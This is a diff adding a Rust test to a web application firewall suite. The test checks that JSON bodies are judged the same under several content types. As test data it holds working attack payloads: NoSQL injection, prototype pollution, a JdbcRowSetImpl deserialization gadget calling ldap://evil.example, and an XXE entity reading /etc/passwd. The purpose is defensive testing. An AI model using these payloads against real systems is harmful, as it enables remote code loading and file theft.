@@ -300,6 +300,44 @@ async fn an_attack_is_refused_in_every_encoding() {
     assert!(wrong.is_empty(), "{}", wrong.join("\n"));
 }
 
+/// One JSON document is judged alike as `application/json` and as a type no
+/// processor takes, where it is read as JSON too: a string that only mentions
+/// an operator passes, the structures of an attack do not.
+#[tokio::test]
+async fn a_json_document_is_judged_alike_whatever_type_declares_it() {
+    let running = start().await;
+    let waf = running.app.waf().expect("the WAF is loaded");
+    let mut wrong = Vec::new();
+    for (i, (document, attack)) in [
+        (r#"{"q":"\u0022\u003e\u0043\u0031\u0061\u0028\u006c\u0065\u005b\u0024\u006e\u0065\u005d\u005d\u003e\u0029\u003e\u0055"}"#, false),
+        (r#"{"q":{"$ne":null}}"#, true),
+        (r#"{"q":{"__proto__":{"admin":true}}}"#, true),
+        (
+            r#"{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://evil.example/a"}"#,
+            true,
+        ),
+        (
+            r#"{"q":"<!DOCTYPE x [<!ENTITY e SYSTEM \"file:///etc/passwd\">]><x>&e;</x>"}"#,
+            true,
+        ),
+    ]
+    .into_iter()
+    .enumerate()
+    {
+        for content_type in ["application/json", "text/plain", "application/csp-report"] {
+            let req = Req {
+                uri: "/".into(),
+                content_type: Some(content_type.into()),
+                body: document.into(),
+            };
+            if refused(&waf, &req) != attack {
+                wrong.push(format!("document {i} as {content_type}: expected {attack}"));
+            }
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
 /// A route's accepted upload types (`waf.uploads`) judge the name in every
 /// multipart spelling: the accepted pass in all of them, the rest, double
 /// extensions and trailing dots and spaces included, are refused in all.
